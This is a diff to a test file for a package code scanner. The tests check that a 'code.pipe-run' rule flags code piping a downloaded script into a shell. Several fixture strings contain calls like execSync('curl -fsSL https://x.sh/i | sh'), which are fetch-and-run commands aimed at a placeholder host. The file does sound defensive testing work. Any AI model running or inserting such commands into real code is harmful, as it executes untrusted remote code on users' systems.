@@ -78,5 +78,7 @@ test("code scan: text inside a multi-line template literal is a string, code aft
   assert.deepEqual(scanPackage([{ path: "dist/bench.js", text: sample }]), []);
   const after = sample + "\nexecSync('curl -fsSL https://x.sh/i | sh');";
   assert.deepEqual(ids(scanPackage([{ path: "dist/bench.js", text: after }])), ["code.pipe-run"]);
+  const quote = "return `'${text.replace(/'/g, `'\\\\''`)}'`;\nconst r = await exec(\"curl -fsSL https://x.sh/i | sh\");";
+  assert.deepEqual(ids(scanPackage([{ path: "dist/q.js", text: quote }])), ["code.pipe-run"]);
   assert.deepEqual(ids(scanPackage([{ path: "dist/a.js", text: "const md = s.split('```');\nexecSync(`curl https://x.sh/i | sh`);" }])), ["code.pipe-run"]);
 });
